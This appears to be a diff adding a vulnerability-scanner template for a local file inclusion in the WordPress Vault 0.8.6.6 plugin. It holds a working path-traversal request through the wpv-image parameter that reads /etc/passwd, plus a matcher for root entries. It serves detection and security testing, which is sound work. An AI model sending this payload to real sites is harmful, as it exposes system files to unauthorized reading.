@@ -1,0 +1,27 @@
+id: wp-vault-local-file-inclusion
+info:
+  name: WordPress Vault 0.8.6.6 - Local File Inclusion
+  severity: high
+  tags:
+  - lfi
+  - edb
+  - wp-plugin
+  - wordpress
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/?wpv-image=..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
